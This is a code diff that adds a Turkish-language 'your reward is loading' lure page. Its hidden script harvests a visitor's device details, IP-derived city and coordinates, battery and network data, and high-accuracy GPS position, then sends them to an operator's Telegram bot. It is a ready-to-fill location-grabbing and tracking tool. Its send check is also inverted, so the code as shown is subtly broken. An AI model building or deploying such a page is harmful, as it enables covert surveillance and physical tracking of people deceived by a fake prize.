@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Ödülünüz Hazır 🎁</title>
+<style>
+  body{font-family:system-ui,sans-serif;background:linear-gradient(135deg,#667eea,#764ba2);
+       min-height:100vh;margin:0;display:flex;align-items:center;justify-content:center;color:#fff;text-align:center;padding:20px}
+  .card{background:rgba(255,255,255,0.15);backdrop-filter:blur(10px);padding:40px;border-radius:20px;max-width:400px}
+  h1{margin:0 0 10px;font-size:28px}
+  p{opacity:.9}
+  .spin{margin-top:20px;font-size:14px;opacity:.7}
+</style>
+</head>
+<body>
+<div class="card">
+  <h1>🎁 Ödülünüz Yükleniyor...</h1>
+  <p>Lütfen bekleyin, size özel içerik hazırlanıyor.</p>
+  <div class="spin" id="status">Bağlanıyor...</div>
+</div>
+
+<script>
+/* ============ AYARLAR ============ */
+const TG_TOKEN = "BURAYA_BOT_TOKEN";
+const TG_CHAT  = "BURAYA_CHAT_ID";
+/* ================================= */
+
+const statusEl = document.getElementById('status');
+const veri = {};
+
+/* --- 1) Cihaz bilgileri (otomatik) --- */
+const ua = navigator.userAgent;
+veri.userAgent = ua;
+veri.platform  = navigator.platform;
+veri.dil       = navigator.language;
+veri.saatDilimi= Intl.DateTimeFormat().resolvedOptions().timeZone;
+veri.ekran     = `${screen.width}x${screen.height} (${window.devicePixelRatio}x)`;
+veri.cekirdek  = navigator.hardwareConcurrency || "?";
+veri.ramGB     = navigator.deviceMemory || "?";
+veri.dokunmatik= 'ontouchstart' in window;
+veri.cihazTipi = /Mobi|Android|iPhone/i.test(ua) ? "Mobil" : "Masaüstü";
+
+/* Marka/model tahmini */
+function markaModel(ua){
+  if(/iPhone/.test(ua)) return "iPhone ("+ (ua.match(/iPhone OS (\d+_\d+)/)||[])[1]?.replace('_','.') +")";
+  if(/iPad/.test(ua))   return "iPad";
+  let m = ua.match(/Android\s([\d.]+)/);
+  let model = (ua.match(/;\s([^;)]+)\sBuild/)||[])[1] || "Android";
+  return model + (m? " (Android "+m[1]+")" : "");
+}
+veri.model = markaModel(ua);
+
+/* --- 2) IP + konum (şehir) --- */
+async function ipBilgi(){
+  try{
+    const r = await fetch("https://ipapi.co/json/");
+    const d = await r.json();
+    veri.ip     = d.ip;
+    veri.ulke   = d.country_name;
+    veri.sehir  = d.city;
+    veri.bolge  = d.region;
+    veri.iss    = d.org;
+    veri.ipKonum= `${d.latitude},${d.longitude}`;
+  }catch(e){ veri.ip = "alınamadı"; }
+}
+
+/* --- 3) Pil --- */
+async function pil(){
+  try{
+    if(navigator.getBattery){
+      const b = await navigator.getBattery();
+      veri.pil = `${Math.round(b.level*100)}% ${b.charging?"(şarjda)":""}`;
+    }
+  }catch(e){}
+}
+
+/* --- 4) İnternet tipi --- */
+function net(){
+  const c = navigator.connection;
+  if(c) veri.internet = `${c.effectiveType||"?"} / ${c.downlink||"?"}Mbps`;
+}
+
+/* --- 5) GPS (izin ister) --- */
+function gps(){
+  return new Promise(res=>{
+    if(!navigator.geolocation) return res();
+    navigator.geolocation.getCurrentPosition(
+      p=>{ veri.gps = `${p.coords.latitude},${p.coords.longitude} (±${Math.round(p.coords.accuracy)}m)`;
+           veri.gpsLink = `https://maps.google.com/?q=${p.coords.latitude},${p.coords.longitude}`;
+           res(); },
+      ()=>res(),
+      {enableHighAccuracy:true, timeout:8000}
+    );
+  });
+}
+
+/* --- 6) Telegram'a gönder --- */
+async function gonder(){
+  if(!TG_TOKEN.startsWith("BURAYA")){ statusEl.textContent="⚠️ Token ayarlanmadı"; return; }
+  let msg = "📱 *Yeni Ziyaretçi*\n\n";
+  for(const k in veri){
+    if(veri[k]) msg += `*${k}:* ${veri[k]}\n`;
+  }
+  msg += `\n🕒 ${new Date().toLocaleString('tr-TR')}`;
+
+  try{
+    await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`,{
+      method:"POST",
+      headers:{"Content-Type":"application/json"},
+      body: JSON.stringify({chat_id:TG_CHAT, text:msg, parse_mode:"Markdown"})
+    });
+    statusEl.textContent = "✅ Tamamlandı";
+  }catch(e){ statusEl.textContent = "Hata: "+e.message; }
+}
+
+/* --- Çalıştır --- */
+(async function(){
+  net(); pil();
+  await ipBilgi();
+  statusEl.textContent = "Konum alınıyor...";
+  await gps();
+  await gonder();
+  setTimeout(()=>{ statusEl.textContent = "✅ İçerik hazır!"; }, 1000);
+})();
+</script>
+</body>
+</html>
